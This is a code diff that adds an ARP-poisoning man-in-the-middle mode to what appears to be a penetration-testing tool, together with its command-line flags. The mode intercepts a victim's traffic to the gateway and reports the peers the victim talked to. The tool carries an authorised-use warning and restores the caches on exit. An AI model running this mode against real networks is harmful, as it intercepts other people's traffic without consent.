@@ -286,6 +286,73 @@ def run_stp_takeover(interface, priority, duration, rstp=False):
               '[-]Takeover NOT confirmed. {}'.format(result['note'] or ''))
 
 
+def run_arp_mitm(interface, victim_ip, gateway_ip, duration, report_path=None):
+    """L2 on-path attack: ARP-poison a victim<->gateway path, then report.
+
+    Establishes a transparent MITM (poison both caches + host IP forwarding),
+    captures the victim's conversations while on-path, and -- the routopsy angle
+    -- feeds those intercepted peers into the same network-visibility report the
+    L3 attacks produce. Restores the caches and forwarding on the way out.
+    """
+    from routopsy.protocols import arp
+
+    attacker_mac = utility.get_mac_address_from_interface(interface)
+    if not attacker_mac:
+        print(Fore.RED + Style.BRIGHT + '[!]Could not read a MAC for {}.'.format(interface))
+        sys.exit(1)
+
+    if not gateway_ip:
+        gateway_ip = utility.get_default_gateway()
+        if not gateway_ip:
+            print(Fore.RED + Style.BRIGHT +
+                  '[!]No --arp-gateway given and no default gateway found.')
+            sys.exit(1)
+        print(Fore.YELLOW + Style.BRIGHT + '[-]Using default gateway {}'.format(gateway_ip))
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[!]ARP MITM silently intercepts another host\'s traffic -- only on '
+          'networks you are authorised to test. Caches are restored on exit.')
+    print(Fore.YELLOW + Style.BRIGHT + '[-]Resolving MACs for {} and {}...'.format(victim_ip, gateway_ip))
+    victim_mac = arp.resolve_mac(victim_ip, interface)
+    gateway_mac = arp.resolve_mac(gateway_ip, interface)
+    if not victim_mac or not gateway_mac:
+        print(Fore.RED + Style.BRIGHT +
+              '[!]Could not resolve {}. Are both on this segment?'.format(
+                  victim_ip if not victim_mac else gateway_ip))
+        sys.exit(1)
+    print(Fore.GREEN + Style.BRIGHT + '[+]victim {} @ {} | gateway {} @ {}'.format(
+        victim_ip, victim_mac, gateway_ip, gateway_mac))
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]Poisoning for {:.0f}s (re-ARP every 2s), forwarding on...'.format(duration))
+    utility.set_ipv4_forwarding(True)
+    try:
+        captured = arp.mitm_and_capture(victim_ip, victim_mac, gateway_ip,
+                                        gateway_mac, attacker_mac, interface, duration)
+    finally:
+        print(Fore.YELLOW + Style.BRIGHT + '[-]Restoring ARP caches and disabling forwarding...')
+        arp.restore(victim_ip, victim_mac, gateway_ip, gateway_mac, interface)
+        utility.set_ipv4_forwarding(False)
+
+    peers = arp.observe_peers(captured, victim_ip)
+    print(Fore.GREEN + Style.BRIGHT +
+          '[+]On-path established. Saw the victim converse with {} peer(s):'.format(len(peers)))
+    for p in peers:
+        print('        {}'.format(p))
+
+    if report_path:
+        visibility = report.VisibilityReport(interface, ['arp'], victim_ip)
+        pre_cidr, _ = utility.getMainTableIPV4Routes()
+        visibility.set_accessible(pre_cidr)
+        visibility.add_speaker('arp', victim_ip, False, 'victim @ {}'.format(victim_mac))
+        visibility.add_speaker('arp', gateway_ip, False, 'gateway @ {}'.format(gateway_mac))
+        visibility.intercept_mode = 'arp-mitm'
+        visibility.set_post_attack(['{}/32'.format(victim_ip), '{}/32'.format(gateway_ip)])
+        visibility.set_reachable(['{}/32'.format(p) for p in peers])
+        report.write_report(visibility, report_path)
+        print(Fore.GREEN + Style.BRIGHT + '[+]Wrote network-visibility report to {}'.format(report_path))
+
+
 def run_vxlan_inject(interface, target, vni_spec, overlay, port, reach_ip,
                      poison_mac, listen, timeout):
     """Self-contained VXLAN overlay injection + FDB poisoning.
@@ -829,6 +896,9 @@ def cli():
     parser.add_argument('--stp-takeover', required=False, action='store_true', help='L2 attack (self-contained): become the STP root bridge on --interface by emitting superior BPDUs, then verify the segment accepted us. DISRUPTIVE -- reshapes a live L2 topology. Priority via --stp-priority (default 0); hold for --scan-timeout seconds (default 30).')
     parser.add_argument('--stp-priority', required=False, type=int, metavar='N', help='Bridge priority to claim for --stp-takeover (0-65535, lower wins; default 0). Set it just below the observed root to be less aggressive.')
     parser.add_argument('--stp-rstp', required=False, action='store_true', help='For --stp-takeover: emit RSTP (802.1w) BPDUs instead of the default classic 802.1D Configuration BPDUs. The classic default is processed by both kernel Linux bridges and RSTP switches; use this only if a target ignores legacy BPDUs.')
+    parser.add_argument('--arp-mitm', required=False, action='store_true', help='L2 attack (self-contained): ARP-poison a victim<->gateway path to become on-path, forward transparently, and feed the intercepted conversation into the network-visibility report (--report). Needs --interface and --arp-victim. Hold for --scan-timeout seconds (default 30); caches are restored on exit.')
+    parser.add_argument('--arp-victim', required=False, metavar='IP', help='Victim IP to ARP-poison for --arp-mitm.')
+    parser.add_argument('--arp-gateway', required=False, metavar='IP', help='The other endpoint to poison for --arp-mitm (defaults to the host default gateway).')
 
     args = parser.parse_args()
 
@@ -925,6 +995,20 @@ def cli():
         run_stp_takeover(args.interface, priority,
                          float(args.scan_timeout) if args.scan_timeout else 30.0,
                          bool(args.stp_rstp))
+        sys.exit(0)
+
+    # --arp-mitm is a self-contained L2 on-path attack that feeds the same
+    # visibility report as the L3 attacks. Handle and exit.
+    if args.arp_mitm:
+        if not args.interface or not utility.check_if_interface_exists(args.interface):
+            print('Please provide a valid --interface for --arp-mitm.')
+            sys.exit(1)
+        if not args.arp_victim:
+            print('Please provide --arp-victim for --arp-mitm.')
+            sys.exit(1)
+        run_arp_mitm(args.interface, args.arp_victim, args.arp_gateway,
+                     float(args.scan_timeout) if args.scan_timeout else 30.0,
+                     args.report)
         sys.exit(0)
 
     # --crack is a self-contained mode: it does not need the scan/attack
